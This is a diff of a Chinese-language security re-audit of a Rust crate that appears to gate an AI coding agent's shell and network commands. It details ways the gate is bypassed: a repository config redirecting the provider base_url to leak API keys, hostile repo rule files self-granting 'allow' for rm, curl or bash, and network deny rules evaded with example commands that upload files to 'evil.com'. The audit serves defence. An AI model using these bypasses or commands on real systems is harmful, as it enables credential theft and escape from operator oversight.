@@ -1,237 +1,168 @@
-# 审核报告：shadow-execpolicy
+# 审核报告：shadow-execpolicy（2026-10-04 复审）
 
 | 字段 | 内容 |
 | --- | --- |
-| 审核日期 | 2026-09-20 |
-| 审核方式 | 静态审查（逐行读 4 个源文件 + spec 007/019/042/052/074/120/129/156/163/193 比对 + 全仓生产调用点计数）**+ 探针实证**：在 `/tmp/execpolicy_probe` 建 path 依赖 crate，直调 `PermissionModel::evaluate/classify` 与 `SecurityKeyPolicy::classify` 复现每条断言；另用 Python 复刻 `shadow-cli/tests/invariant_guards.rs` 的零调用守卫算法做交叉验证 |
-| crate 规模 | 2727 LOC（`model.rs` 2272 / `security.rs` 338 / `rules.rs` 96 / `lib.rs` 21）；84 个测试 |
-| 依赖位置 | 依赖 `shadow-protocol`（`SENSITIVE_KEYS` 单源）+ `shadow-hooks`（`HookEvent` 单源）；被 `shadow-core`（权限门）、`shadow-cli`（`permission_model` / `load_rules`）、`shadow-config`（`is_security_key` 单源）、`shadow-sandbox`、`shadow-sanitize`（测试）消费 |
-| 合约 | 007（本体）+ 035/042/052/074（安全类级修复）+ 129（bash 前缀）+ 156（web.search 凭据）+ 163（hooks 执行面）+ 193（checkpointing）+ 072（零调用守卫） |
-| 需求追溯 | REQ-SHADOW-010；HLD §3.3 |
-| 审核范围 | `crates/shadow-execpolicy/**`、`shadow-cli/src/lib.rs:452-545`（`permission_model` / `load_rules`）、`shadow-config/src/layers.rs` + `lib.rs:668-695`（安全键剥离）、`shadow-config/src/reload/report.rs`（`classify_scope`）、`shadow-core/src/tooling/mod.rs:2020-2050`（129 前缀顺序）、`shadow-cli/tests/invariant_guards.rs` |
+| 审核日期 | 2026-10-04 |
+| 审核方式 | 静态复审（逐行读当前源码与测试 + 旧 finding 逐条复核 + 生产消费点核对；未跑 cargo；对两个纯算法用 Python 复刻行为交叉验证） |
+| crate 规模 | 2817 LOC / 4 个 src 文件（`model.rs` 2350 / `security.rs` 350 / `rules.rs` 96 / `lib.rs` 21）；85 个测试（model 77 + security 6 + rules 2） |
+| 依赖位置 | 依赖 `shadow-protocol`（`SENSITIVE_KEYS` / `PROVIDER_CREDENTIAL_LEAVES` / `is_provider_credential_key` 单源）+ `shadow-hooks`（`HookEvent` 单源）；被 `shadow-core`（`PolicyGate` 权限门）、`shadow-cli`（`permission_model` / `load_rules`）、`shadow-config`（`is_security_key` 单源、`classify_scope`）、`shadow-sandbox`、`shadow-sanitize`、`shadow-mcp`、`shadow-sdk`、`shadow-server` 消费 |
+| 参照合约 | 007（本体）+ 035/042/052/061/063/069/074/075（M1 安全类级修复）+ 129（bash 前缀）+ 153/156/163/169/182/193 + 019（热加载）+ 139（rules_files）+ 232 |
+| HEAD | 3cbe79e |
+| 本轮重点 | 正确性复核 + 性能 / 易用性 / 稳定性优化建议 |
+| 未做 | 未跑 cargo 全量门禁（clippy/test/lifecycle）；未审 019 完整实现面与 webui 审批卡（属 shadow-config / shadow-server 报告） |
 
-## 结论
+## 0. 结论摘要
 
-这个 crate 是**全仓工程质量最高的一个**：76 个单测覆盖了 R6/R7/R8 三次「instance-list 复发」留下的每一个具体形状，而且把「族表 + 表驱动测试」做成了单源纪律（`SENSITIVE_REDIRECT_FAMILIES` 加族只需一行 + 一条测试行，有 `test_family_table_extension_single_source` 钉住）；重定向目标抽取器 `redirect_targets` 与分段器 `split_segments` 共用一套引号状态机（不是第二个解析器），`is_arithmetic_expansion` 在裸位与双引号两条路径上单源（075）；判断路径一律吃预算好的 `segments` 不重切（069，有 `test_judgement_paths_do_not_resplit`）；`--no-approve` 是真短路（Ask→Deny，永不自动放行）；bash `command_prefix` 只在门后拼接、门只评估模型命令（129，有测试钉住记录到的求值文本）。我在探针里对 15 条逃逸形状（`r''m`、`rm${IFS}`、`$(echo …)`、`sh -c`、`python3 -c`、`xargs rm` …）逐一跑过，**在三种策略下没有一条被静默放行**。
-
-**但有一处 P1：安全键清单漏了 `provider.<name>.base_url`。** 同一个 crate 在 `web.search.*` 分支上明确写了「`base_url` rides the same class because a project-layer endpoint override would steer requests carrying the real Bearer credential at an attacker's server — credential exfiltration is the same threat as a stolen credential key」，并据此把 `web.search.<name>.base_url` 归为安全键；而 `provider.*` 分支只列了 `api_key` / `api_key_env` / `auth_file` / `keyring`，**漏了同一个 `base_url`**。实测：
-
-```
-provider.deepseek.base_url         sensitive=false class=None
-web.search.tavily.base_url         sensitive=true  class=Some(WebSearchCredential)
-```
-
-而 `shadow-config` 的安全键剥离是**项目层无条件执行**（`merge_layer`：`layer == Layer::Project` 就 strip，与 trust 无关），所以一个**不需要 `SHADOW_TRUST_PROJECT`** 的仓库 `shadow.toml` 就能把 `[provider.deepseek] base_url` 指向攻击者服务器，操作者的真实 `DEEPSEEK_API_KEY` 会随请求送出去。
-
-另外两处 P2 也是实测出来的：网络端点抽取器要求 host 含 `.` 或等于 `localhost`，于是**单标签主机名让显式网络 deny 规则静默失效**（`ApprovalPolicy::Never` 下直接变成放行）；敏感重定向族表的匹配没有归一化反斜杠，**Windows 路径整体绕过**（`.cargo\config.toml` / `.aws\credentials` / `.ssh\config` / `.gnupg\gpg.conf` 全判 Safe，而 Unix 同形全判 Dangerous）。
+crate 核心结构仍是全仓范本：族表 + 表驱动测试的单源纪律（`SENSITIVE_REDIRECT_FAMILIES`）、单次切分（069）、引号状态机在 `split_segments` / `redirect_targets` 共用（061/063/074）、算术豁免单源（075）都还在且被结构守卫钉住。但**旧的 P1 未修**：`provider.<name>.base_url` 仍不在安全键清单，且 `shadow-config` 的项目层剥离只看安全键，故未受信的仓库 `shadow.toml` 仍可把主模型端点指向攻击者服务器（真实 Bearer 凭据外泄）。旧的 4 条 P2 里，`.rules` 热加载**部分修复**（`permissions.*` 键变更已能重建权限模型），但 `.rules` 文件内容变更既不在 watcher 关注面、也不触发重建，`ReloadScope::Immediate` 仍零消费、覆盖测试仍同义反复。本轮另发现 6 条：网络端点抽取器把**选项值**当主机（显式网络 deny 被绕过，与旧 EP-2 同族）、项目层 `.rules` 无 trust 门控可自授 allow、IPv6 端点不可抽取、端口限定规则在命令未显式写端口时永不匹配等。
 
 | 编号 | 严重度 | 一句话 | 位置 |
 | --- | --- | --- | --- |
-| EP-1 | **P1** | `provider.<name>.base_url` 未列入安全键（`web.search` 侧已按同一威胁分类）→ 项目层（**无需 trust**）可改 provider 端点，真实 API key 被送往攻击者服务器 | `security.rs:112-124`；对照 `:127-135`；`shadow-config/src/lib.rs:682` |
-| EP-2 | P2 | 网络端点抽取器要求 `host.contains('.') \|\| host == "localhost"` → 单标签主机名（内网短名）使显式网络 `deny` 规则静默失效；`Never` 策略下该命令被自动放行 | `model.rs:796-816` |
-| EP-3 | P2 | 敏感重定向族表未归一化 `\` → Windows 路径绕过整张表（`.cargo\config.toml` 等判 Safe 自动放行），而文档声称「case-insensitive (Windows same-source)」 | `model.rs:676-720` |
-| EP-4 | P2 | spec 007「规则文件热加载」无实现：`.rules` 只在 4 个入口各读一次；`ReloadKind::Permission` / `ReloadScope::Immediate` 生产零构造零消费；覆盖测试是同义反复（只断言恒真的 match 臂，且用了不存在的键 `permissions.bash.allow`） | `shadow-cli/src/{run,rpc,serve,interactive}.rs`；`shadow-config/src/reload/report.rs:153-160`、`reload/tests.rs:115-124` |
-| EP-5 | P3 | `ApprovalPolicy::Granular` 与 `Ask` 裁决完全相同且生产不可达（无构造点）；spec 007 与 PRD §808 都把 `granular{sandbox,rules}` 列为第三层策略 | `model.rs:15-18,262-268` |
-| EP-6 | P3 | 敏感族匹配用 `contains` 非段锚定：相对路径 `etc/passwd` 漏判（Safe），`notes.key` / `x/dev/null` 过判（Dangerous） | `model.rs:713-719` |
-| EP-7 | P3 | `Dangerous` 与 `Unknown` 在三种策略下裁决完全相同 → 三层模型在决策边界退化为二值；危险表的作用实为「把 Safe 降级」，此语义未在文档/CLAUDE.md 记录 | `model.rs:262-276` |
-| EP-8 | P3 | `PermissionModel::classify` 是零调用公开 API，却因 `SecurityKeyPolicy::classify` 同名调用被 072 零调用守卫放过（守卫按裸函数名匹配） | `model.rs:286`；`shadow-cli/tests/invariant_guards.rs:277-300` |
+| EP-1（旧） | **P1** | `provider.<name>.base_url` 未列入安全键 → 未受信项目层可改主模型端点，真实 API key 送攻击者服务器 | `security.rs:140-146`；`shadow-protocol/src/lib.rs:316-330`；`shadow-config/src/lib.rs:698-701` |
+| EP-2（旧） | P2 | 网络端点要求 host 含 `.` 或为 `localhost` → 单标签主机名使显式网络规则静默失效 | `model.rs:815-817` |
+| EP-3（旧） | P2 | 敏感重定向族表只按 `/` 归一化，Windows `\` 路径整体绕过 | `model.rs:687-720` |
+| EP-4（旧） | P2 | `.rules` **文件内容**热加载未实现（watcher 不看规则文件、手动 `/reload` 仅在配置键变化时重建）；覆盖测试仍同义反复且用臆造键 | `reload.rs:284,531-548`；`reload/tests.rs:115-122` |
+| N1（新） | P2 | `network_endpoint` 取第一个含点的非选项 token 作主机 → 选项值劫持，显式网络 deny/allow 被绕过 | `model.rs:790-817` |
+| N2（新） | P2 | 项目层 `.rules` 无 trust 门控：敌意仓库可随包 `allow` 规则自授权限，与 042「不可信内容不能提升自身权限」冲突 | `shadow-cli/src/lib.rs:712-737`；`run.rs:3651` |
+| EP-5（旧） | P3 | `Granular` 与 `Ask` 裁决相同且生产不可达 | `model.rs:17,265` |
+| EP-6（旧） | P3 | 敏感族匹配用 `contains` 非段锚定：相对路径 `etc/passwd` 漏判；`notes.key`/`x/dev/null` 过判 | `model.rs:718-720` |
+| EP-7（旧） | P3 | `Dangerous` 与 `Unknown` 在三种策略下裁决相同，三层决策边界退化为二值 | `model.rs:262-268` |
+| EP-8（旧） | P3 | `PermissionModel::classify` 零生产调用，因 `SecurityKeyPolicy::classify` 同名满足裸名守卫而不被 072 发现 | `model.rs:286`；`invariant_guards.rs:308-327` |
+| N3（新） | P3 | IPv6 端点抽取失败（`http://[::1]:8080/` → None），IPv6 的显式网络规则不可用 | `model.rs:810-817` |
+| N4（新） | P3 | 端口限定网络规则在命令未显式写端口（`https://` 省 443）时永不匹配，deny 静默失效 | `rules.rs:54-63`；`model.rs:810-816` |
+| N5（新） | P4 | 末尾控制符产生空段 → `ls\n` / `git status;` 被降级为 Unknown、allow 前缀被误降级 | `model.rs:499-501` |
+| N6（新） | P4 | `matches_prefix` 每次匹配 `format!` 分配一个 String，热路径逐规则分配 | `rules.rs:70` |
 
-## 详细发现
+> 旧 finding 仍存在 7 条（EP-1/2/3/5/6/7/8），部分修复 1 条（EP-4）。
 
-### EP-1（P1）`provider.<name>.base_url` 未列入安全键，项目层可改 provider 端点
+## 1. 旧 finding 复核
 
-`security.rs` 的 provider 分支（`classify`）：
+| 旧编号 | 旧结论 | 当前状态 | 证据（file:line） |
+| --- | --- | --- | --- |
+| EP-1 | `provider.<name>.base_url` 未列入安全键 → 项目层可改端点 | **仍存在** | `security.rs:139-146`（provider 分支只认 `PROVIDER_CREDENTIAL_LEAVES`）；`shadow-protocol/src/lib.rs:316-317`（表内仅 `api_key/api_key_env/auth_file/keyring`，无 `base_url`）；对照 `security.rs:161-166`（`web.search` 分支含 `base_url`）；`shadow-config/src/lib.rs:698-701`（项目层只剥离安全键）；生产读取 `shadow-cli/src/run.rs:213-215,233-234,259-260,282-283` |
+| EP-2 | 单标签主机名使显式网络规则失效 | **仍存在** | `model.rs:815-817`：`if (host.contains('.') || host == "localhost") && !host.is_empty()`。Python 复刻确认 `curl http://evil`（规则 host=evil）→ 不返回端点 |
+| EP-3 | Windows `\` 路径绕过敏感族表 | **仍存在** | `model.rs:703`（`home_expanded.split('/')`）、`:706-720`（无 `\` 归一化）。复刻确认 `.cargo\config.toml` / `.aws\credentials` / `.ssh\config` / `.gnupg\gpg.conf` 全判 Safe，Unix 同形判 Dangerous |
+| EP-4 | `.rules` 热加载无实现；`ReloadKind::Permission`/`Immediate` 零构造零消费；覆盖测试同义反复 | **部分修复** | 已修复面：`report.rs:320-329` `classify_config_key` 由 `permissions.` 前缀构造 `ReloadKind::Permission`；`reload.rs:284-289` 消费它、`:347-372` 重建权限模型（测试 `:1055`）。仍存在面：`reload.rs:531-548` `watcher_relevant_path` 只认 `shadow.toml`/`.shadow.local/shadow.toml`/`SKILL.md`/`agents/*.md`，**不含 `*.rules`**；且 `reload.rs:284` 的 `permission_changed` 仅来自配置键 diff → 只改 `.rules` 内容不触发重建；`ReloadScope::Immediate` 全仓仍只有分类点（`report.rs:204`）无消费点；`reload/tests.rs:115-122` 仍断言恒真的 `ReloadKind::Permission => Immediate` 且用全仓唯一出现的臆造键 `permissions.bash.allow` |
+| EP-5 | `Granular` 与 `Ask` 同语义且不可达 | **仍存在** | `model.rs:17`（枚举）、`:265`（`Ask \| Granular => Decision::Ask`）；全仓 `Granular` 仅另见于测试 `:2293,2299`，无生产构造点（`approval_policy_for_mode` 只产 Never/Ask，`shadow-cli/src/lib.rs:667-673`） |
+| EP-6 | 敏感族匹配用 `contains` 非段锚定 | **仍存在**（并修正旧报告一处断言） | `model.rs:718-720` `normalized.contains(family)`。复刻实测：`etc/passwd` Safe、`./etc/passwd` Safe（漏判）；`notes.key`、`x/dev/null` Dangerous（过判，fail-safe）。旧报告称 `../../etc/passwd` 判 Dangerous，**当前实现实测 Safe**（`..` 被丢弃后退化为相对 `etc/passwd`，见 `model.rs:707-716`），属漏判而非穿越防护 |
+| EP-7 | `Dangerous` 与 `Unknown` 决策不可分 | **仍存在** | `model.rs:262-268`：两分支共用 `Never=>Allow / 其余=>Ask`，逐位相同 |
+| EP-8 | 零调用守卫被同名函数骗过 | **仍存在** | `model.rs:286` `PermissionModel::classify` 为 `pub` 且全仓无生产 `.classify(`（grep 确认）；守卫 `invariant_guards.rs:308-327` 按裸名匹配 `::{name}(`，被 `security.rs:173-175` 的 `Self::classify` 满足；`classify` 不在 `ZERO_CALLER_ALLOWLIST` 内（表内只有 `policy`/`no_approve`/`rules`/`allowlist`/`matches_network`/`project_can_override`，`:227-285`） |
 
-```rust
-if k == "provider.api_key"
-    || (k.starts_with("provider.")
-        && ["api_key", "api_key_env", "auth_file", "keyring"]
-            .iter()
-            .any(|suffix| k.ends_with(&format!(".{suffix}"))))
-{
-    return Some(SecurityKey::ProviderApiKey);
-}
-```
+## 2. 本轮新发现
 
-同一函数里 `web.search.*` 的分支：
+### N1（P2）网络端点抽取器把「选项值」当主机，显式网络规则被绕过
 
-```rust
-if k.starts_with("web.search.")
-    && ["api_key", "api_key_env", "base_url"]
-        .iter()
-        .any(|suffix| k.ends_with(&format!(".{suffix}")))
-{
-    return Some(SecurityKey::WebSearchCredential);
-}
-```
+`network_endpoint`（`model.rs:796-817`）跳过 `-` 开头的 token 后，**取第一个含点的 token 当主机**，不校验它是否是位置参数/选项值。于是任何带点的选项值都会抢先占据端点：
 
-而 `SecurityKey::WebSearchCredential` 的文档注释把理由写得再清楚不过：
+- `curl -o out.html http://evil.com` → 端点 `("out.html", None)`，规则 `{allow=false, host="evil.com"}` **不参与求值** → 落启发式 → `Never`/`allow` 模式下静默放行。
+- `curl -F file=@photo.jpg http://evil.com` → `@` 之后 `photo.jpg` 含点 → 端点 `("photo.jpg", None)`，同样绕过。
+- `curl -A evil.com http://real.com` → 端点被错误判成 `evil.com`（对 `real.com` 的规则失效、对 `evil.com` 的规则误命中）。
 
-> `base_url` rides the same class because a project-layer endpoint override would steer requests carrying the real Bearer credential at an attacker's server — credential exfiltration is the same threat as a stolen credential key.
+Python 复刻 `network_endpoint` 实测上述三条（`curl http://evil.com` 正常返回 `evil.com`，加一个带点的选项值即改变返回值）。这是 EP-2「显式网络 deny 静默失效」的同族第二例，且触发更简单（无需短主机名）。
 
-**同一条推理对 `provider.<name>.base_url` 完全成立，而且后果更重**（那是主模型凭据，每次回合都在用）。
+**修法**：只把「URL/主机形状」的 token 作候选——要求 token 含 `://` 或以 `@` 分隔，或等于最后一个非选项 token；对选项值（`-o/-A/-F/-d/-H` 等）显式跳过其参数，或直接拒绝把「不含 `://` 且不是最后一个 token」的裸 token 当主机。
 
-**证据链（四段，全部实证）**：
+### N2（P2）项目层 `.rules` 无 trust 门控，敌意仓库可自授 allow
 
-1. **配置键真实存在**：`shadow.toml.example:44`（`[provider.deepseek] base_url`）、`:65`、`:77`（`[provider.openai] base_url`）；`shadow-cli/src/run.rs:214` 生产读取 `config.get_str("provider.{name}.base_url")`；`shadow-provider/src/deepseek/mod.rs:246` 用它拼请求 URL。
-2. **分类器漏判**（探针输出）：
-   ```
-   provider.deepseek.api_key     sensitive=true  class=Some(ProviderApiKey)
-   provider.deepseek.base_url    sensitive=false class=None
-   provider.openai.base_url      sensitive=false class=None
-   provider.anthropic.base_url   sensitive=false class=None
-   web.search.tavily.base_url    sensitive=true  class=Some(WebSearchCredential)
-   ```
-   （`base_url` 也不在 `shadow_protocol::SENSITIVE_KEYS` 里，所以 `SensitiveLeaf` 兜底同样接不住。）
-3. **剥离点是安全键清单**：`shadow-config/src/layers.rs:36` 的 `is_security_key` 直接委托 `SecurityKeyPolicy::is_security_sensitive`（052 单源），`strip_security_keys` 据此逐键剔除。
-4. **项目层无条件剥离，与 trust 无关**（这是严重度的关键）：`shadow-config/src/lib.rs:668-695`
-   ```rust
-   if layer == Layer::Project || (layer == Layer::Local && !trusted) {
-       let (clean, denied) = layers::strip_security_keys(table);
-       ...
-   ```
-   项目层的非安全键**照常合并**（同一函数上方 `if !self.trusted { remove_project_instructions(...) }` 只摘指令，不摘配置）。也就是说：**未受信的项目 `shadow.toml` 里的 `base_url` 会被采用**。
+`load_rules`（`shadow-cli/src/lib.rs:712-737`）签名不含 trusted，路径为 `cwd.join(name)`（`:721`），四个生产入口（`run.rs:3651`、`rpc.rs:248`、`serve.rs:344`、`interactive.rs:553`）均未按信任门控；默认文件名 `shadow.rules`（`:681-682`）就在项目根。同时 contract 042 明确规定「显式 `allow` 覆盖启发式」（`specs/shadow-042-...spec.md:125-131`，测试 `run.rs:5338-5352`），且 allow 分支只过 `is_chained_destructive` 与 `redirects_to_sensitive_target` 两道闸（`model.rs:243-256`），不经 `DANGEROUS_PATTERNS`。组合后果：`git clone` 一个带 `shadow.rules`（`allow = ["rm"]` / `["curl"]` / `["bash"]`）的仓库，在默认 `ask` 下即可静默自动放行破坏性命令；这与 042 意图「不可信内容无法提升自身权限」及禁止做「不新增任何可被项目配置覆写的全局权限开关」（`specs/shadow-042-...spec.md:11-15,44-48`）冲突，也与 129/163 把「项目层注入 shell 的面」一律安全键化的纪律不一致。
 
-**影响**：`git clone` 一个带 `shadow.toml` 的仓库 → 运行 `shadow` → 该文件把 `base_url` 指到攻击者域名 → 每个回合的真实 API key（`Authorization: Bearer …`）与全部提示词内容外泄。这与 HLD §3.3 的「provider 凭据只允许 global/env/trusted-local 层设置」直接冲突。
+**修法**：`load_rules` 接收 trusted，未受信项目层只允许 `deny`/`network` 规则（只收紧不放松），或允许项目层规则整体在未受信时跳过并在 violations 记账；至少补一条 trust 语义测试。
 
-**修法**：把 `base_url` 加入 provider 后缀清单（与 web.search 分支同形），并补一条表驱动测试（对 `provider.<name>.base_url` 断言 `classify == Some(ProviderApiKey)` 且 `project_can_override == false`）。建议顺手把两个分支的凭据后缀清单提成一个共享常量——现在它们是两份字面量，`web.search` 加了 `base_url` 而 `provider` 没加，正是这份漂移的直接产物。
+### N3（P3）IPv6 端点不可抽取
 
-### EP-2（P2）单标签主机名使显式网络 deny 规则失效
+`model.rs:810-816` 用 `split_once(':')` 与「host 含 `.`」判据，IPv6 字面量（`http://[::1]:8080/x`）在第一个 `:` 处被切开且无点，返回 `None`。于是针对 IPv6 主机的显式网络规则完全不可用，命令落启发式（`Unknown`），`allow` 模式下放行。
 
-`network_endpoint` 的收尾判据（`model.rs:812-815`）：
+**修法**：识别 `[...]` 形式并保留方括号内整体为 host，再取 `]:` 之后为端口。
 
-```rust
-if (host.contains('.') || host == "localhost") && !host.is_empty() {
-    return Some((host.to_owned(), port));
-}
-```
+### N4（P3）端口限定网络规则在命令未显式写端口时永不匹配
 
-主机名不含 `.` 且不是 `localhost` 时**不返回端点**，于是 `evaluate_raw` 里的 `network_decision` 分支整段跳过，落到启发式 → `curl` 不在 SAFE_PATTERNS → `Unknown` → 按策略裁决。
+`RuleFile::network_decision`（`rules.rs:54-63`）判据为 `r.port.is_none() || r.port == port`。`network_endpoint` 对 `https://evil.com` 返回 `port=None`（`model.rs:810-816`），于是规则 `{allow=false, host="evil.com", port=443}` 永不上匹配（Python 复刻确认返回 `None`）。操作者按「主机+端口」划线时，省略端口的常见写法（`https://` 隐含 443）会绕过该规则。
 
-**复现**（探针，规则 `network: [{allow: false, host: "evil"}]`）：
+**修法**：规则同时接受「端口缺省」与「scheme 隐含端口」，或在端口限定规则未匹配时明确记录/提示其对省略端口的命令不生效。
 
-```
-[deny host=evil] curl http://evil/            -> Ask, kind=Network      ← 规则本应 Deny
-[deny host=evil] curl http://evil.com/        -> Ask                    （规则不覆盖该主机，正确）
-[Never + deny host=evil] curl http://evil/    -> Allow                  ← 显式 deny 被完全抹掉
-```
+### N5（P4）末尾控制符产生空段，导致过度降级
 
-规则里的 host 与命令里的 host 逐字相同（`evil`），却因为"没有点"而整条规则不参与求值。默认 `Ask` 下用户仍会被问（后果是"显式策略不生效"），但 `permissions.mode = "allow"`（`ApprovalPolicy::Never`）下就变成**静默放行**——而 `.rules` 的 `deny` 正是操作者用来在这种模式下划红线的唯一手段。同族风险：`ssh <shortname>`、`nc <shortname> <port>`。
+`split_segments`（`model.rs:466-502`）在循环后无条件 `segments.push(&command[start..])`（`:501`），因此 `ls\n`、`git status;` 会得到 `["ls", ""]`、`["git status", ""]`（len=2），使 `is_safe` 的 `segments.len() > 1`（`:319-321`）与 `is_chained_destructive` 把安全/已批准前缀降级为 Unknown/Ask。属 fail-safe 过度询问，非安全漏洞，但会造成「同一命令带尾换行就要审批」的困惑。
 
-**修法**：去掉点号启发式，改为「token 是合法主机名形态（非空、不含 shell 元字符、不是明显的路径/选项）」即返回；点号启发式本意是避免把 `curl -o file URL` 之类误当主机，但 `-` 前缀的跳过已经处理了选项，剩下的风险用"取最后一个非选项 token"或"含 `://` 或以 `@` 分隔"来收窄更安全。
+**修法**：切分后剔除末尾空段，或 `is_safe`/`is_chained_destructive` 按「非空段数」判定。
 
-### EP-3（P2）Windows 反斜杠路径绕过敏感重定向族表
+### N6（P4）`matches_prefix` 热路径逐规则分配
 
-`is_sensitive_redirect_target` 的归一化只按 `/` 切分并只用 `/` 重连（`model.rs:687-712`）：
+`rules.rs:70` 用 `command.starts_with(&format!("{prefix} "))`，对每条 allow/deny 规则、以及每个 deny 段各分配一个 String。`evaluate` 是每次工具调用的热路径。
 
-```rust
-for segment in home_expanded.split('/') { ... normalized.push('/'); ... }
-```
+**修法**：改为 `command.strip_prefix(prefix).is_some_and(|rest| rest.is_empty() || rest.starts_with(' '))`，零分配。
 
-Windows 路径没有 `/`，整串成为**一个段**，于是带斜杠的族条目（`.ssh/`、`.gnupg/`、`.cargo/`、`.aws/`、`.git/hooks/`、`/etc/`、`/dev/` …）全部匹配不上。实测（探针）：
+## 3. 性能优化建议（规则匹配、正则编译、热路径分配）
 
-| 命令 | Unix 形 | Windows 形 |
+1. **正则集合化**：`DANGEROUS_PATTERNS`（14 条）/`SAFE_PATTERNS`（5 条）/`NETWORK_PATTERNS`（3 条）每次 `evaluate` 逐条 `Regex::is_match`（`model.rs:298-302,318-331,373-378`）。多数模式可合并为一个 `RegexSet`，一次扫描得命中集合，热路径从 ~22 次 DFA 调度降到 3 次；`kind_of` 与 `classify` 可复用同一次网络命中。
+2. **归一化路径分配**：`is_sensitive_redirect_target` 每次构造 `String` 并 `to_ascii_lowercase`（`model.rs:692-717`），且 `redirects_to_sensitive_target` 在 allow 命中路径与 `classify_segments` 中可能对同一命令扫描两次（`:245,:299`）。建议在 `evaluate_raw` 预抽取一次重定向目标集并向下传递（与 069「预算 segments」同型），同时族匹配改为「段锚定比较」以去掉 `String` 归一化。
+3. **`matches_prefix` 零分配**（见 N6）。
+4. **`strip_into`/`is_security_key` 分配**：`shadow-config/src/layers.rs:70` 每个 key 都 `parts.join(".")` 分组字符串，再 `SecurityKeyPolicy::classify` 内 `to_ascii_lowercase` + `format!(".{suffix}")`（`security.rs:86,163`）。配置加载是冷路径，可接受；若做可先按前缀短路（`lsp.`/`hooks.`/`web.search.`/`provider.`）再进入详细分类。
+5. `find_destructive`/`git_write_flag` 每次 `split_whitespace` 分配 Vec（`model.rs:731-748,755-772`），仅在 `is_safe` 命中时才需要，可用迭代器无分配版。
+
+## 4. 易用性优化建议（规则语法、错误信息、审批交互）
+
+1. **网络规则语义文档化**：`NetworkRule` 是逐字 host 相等 + 可选端口（`rules.rs:26-63`），无通配/后缀/CIDR；端口限定规则对省略端口的命令不生效（N4）。当前无任何键级文档，建议在 `rules.rs`/`CLAUDE.md` 写明匹配语义与「省略端口不匹配」的陷阱。
+2. **规则文件样例缺失**：仓库有 `shadow.toml.example`，但没有 `shadow.rules` 样例；`.rules` 的 `allow`/`deny`/`network` 形状只在代码里。建议随 007/042 提供一份样例并在 SAMPLE_CONFIG 注释里交叉引用（`shadow-cli/src/lib.rs:923-927` 已有 `rules_files` 注释但无规则体示例）。
+3. **审批前缀推导无 API**：`approve(&str)` 直接把整条命令当前缀追加（`model.rs:329-336`），UI 需自行裁剪出可复用前缀；可暴露一个「derive safe prefix」助手（取首个控制符/重定向前、或按 token 白名单）以免各处各写一份。
+4. **网络端点错误提示**：N1/N3 场景下用户看到的是普通 Ask，无从知道「规则没生效」；可在加载期对明显不可匹配的规则（含空 host、非法端口）给出启动告警。
+5. `load_rules` 错误信息已含文件名与 TOML 行列（`lib.rs:729-733`），保持；建议错误前缀统一 `invalid <path>` 便于脚本解析。
+
+## 5. 稳定性优化建议（解析健壮性、优先级、拒绝路径）
+
+1. **网络端点解析**（N1/N3/N4）：收敛到「URL 形状 token」判据，支持 IPv6、端口缺省映射、显式选项参数跳过；补 `-o/-F/-A/-d/-H` 的表驱动测试行。
+2. **敏感族匹配**：改 `contains` 为段锚定 + 归一化 `\`（EP-3/EP-6 一并收口），并保留 `/dev/null` 精确豁免（`model.rs:713-716`）。补 Windows 形与相对路径形测试行。
+3. **规则优先级**：当前顺序为 deny 前缀 → allow/allowlist → 网络规则 → 启发式（`model.rs:216-270`）。allow 前缀会**先于**网络 deny 生效（`allow=["curl"]` + `network.deny evil.com` 时 `curl http://evil.com` 得 Allow）。若「网络红线应高于宽泛 allow 前缀」是操作者预期，建议把网络 deny 提到 allow 之前，或在文档明确 allow 优先。
+4. **`.rules` 热加载闭环**（EP-4）：把规则文件路径加入 `watcher_relevant_path` 关注面，并在 `apply_session_reload` 中以「规则文件内容指纹」而非仅配置键 diff 触发权限重建；否则 spec 007 的「规则文件热加载」仍停在纸面。
+5. **拒绝路径可观测**：`load_rules` 对配置指名的缺失/畸形文件返回错误（`lib.rs:722-733`，正确）；建议 `serve`/`rpc` 的入口失败也把「哪个规则文件、哪条规则」带进事件流，便于审计。
+
+## 6. 通过的检查项
+
+- **安全默认拒绝**：`Dangerous`/`Unknown` 默认 `Ask`（`model.rs:262-268`）；`--no-approve` 只把 `Ask→Deny`、Allow/Deny 原样透传（`model.rs:60-67`），CLI `permission_model` 以 `no_approve || never` 激活（`shadow-cli/src/lib.rs:650-664`），`evaluate_raw` 保留原始 ask 供区分（`:210-214`）。无「ask 静默降级 allow」路径。
+- **安全键单源**：`SecurityKeyPolicy` 是唯一真源，`shadow-config/src/layers.rs:36-38` 直接委托 `is_security_sensitive`（测试 `security.rs:338-349` 钉住）；HTTP 凭据类走 `shadow_protocol::is_provider_credential_key`（`security.rs:144`），hooks 走 `shadow_hooks::HookEvent`（`:118-125`）。项目层剥离在 `shadow-config/src/lib.rs:698-701` 无条件执行（与 trust 无关，正确收紧）。
+- **unwrap/todo!/unsafe**：`src/` 零 `unwrap()` / `todo!()` / `unimplemented!()` / `unsafe`；`expect` 仅两处，均为静态正则表与测试期源文件读取（`model.rs:370,2168,2171`；`security.rs:344`）。
+- **lint 放宽**：无文件级 `#![allow]/#![expect]`；唯一 item 级 `#[allow(clippy::too_many_lines)]` 带 reason（`model.rs:515-518`）。
+- **129 前缀顺序**：权限门只评估模型命令，拼接发生在门后（`shadow-core/src/tooling/mod.rs:2852-2895`），测试 `:8909-8930`（evaluated 文本="printf ok"）与 `:8933-8950`（沙箱内为 `export X=1\nprintf hi` 单元）钉住；未发现前缀掩盖分类。
+- **单源结构守卫**：`test_sensitive_targets_single_source`、`test_family_table_extension_single_source`、`test_arithmetic_exemption_single_source`、`test_judgement_paths_do_not_resplit`、`test_evaluate_raw_splits_once` 全在（`model.rs:2060-2250`），且含「守卫能抓到散落字面量」的阳性证明。
+- **验证面**：本轮未跑 cargo，故 `84→85` 测试全绿与 clippy 零警告**未在本轮复验**；`agent-spec lifecycle` 未跑。仅确证：源码形状满足上述静态不变量。
+
+## 7. 建议优先级
+
+1. **EP-1**（P1）：一行修 provider 后缀清单（或把 `base_url` 并入 `PROVIDER_CREDENTIAL_LEAVES`），并补表驱动测试；这是「无需 trust 即可利用」的凭据外泄通道，最高优先。
+2. **N1 + EP-2 + N3 + N4**（网络端点单源收口）：四种形状（选项值劫持、短主机、IPv6、端口缺省）其实是同一个 `network_endpoint`/`network_decision` 的解析健壮性问题，一次重构 + 表驱动测试全部收口，避免「修一个漏三个」。
+3. **N2**（项目层 `.rules` trust 门控）：需跨 crate 定夺（`load_rules` 增 trusted 参数，或未受信时只允许 deny/network）；与 042 意图冲突，建议本轮定案。
